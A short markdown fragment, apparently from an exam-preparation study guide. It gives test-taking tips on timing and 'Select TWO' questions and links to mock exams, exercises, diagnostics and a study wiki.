+- [ ] Double-check **`Select TWO`** items have exactly 2 complementary answers.
+- [ ] Flag & move at **90 seconds** so you finish all 70 questions with a review buffer.
+- **Practice next:** [Progressive Exercises (L1–L3)](../Scenario-Bank/Progressive-Exercises.md) → [Mock-Exam-14 (35Q Verbose Traps)](../Mock-Exams/Mock-Exam-14-Verbose-Reading-Pressure-Hard.md) → [Mock-Exam-12 (70Q Sim)](../Mock-Exams/Mock-Exam-12-Full-Length-Split-Pane-Sim.md) → [Artifact Diagnostics (`AD01`–`AD25`)](../Artifact-Diagnostics/Diagnostics.md) → [Error Notebook](../Error-Notebook.md) → [Browser Study Wiki & Exam Simulator](../docs/README.md).
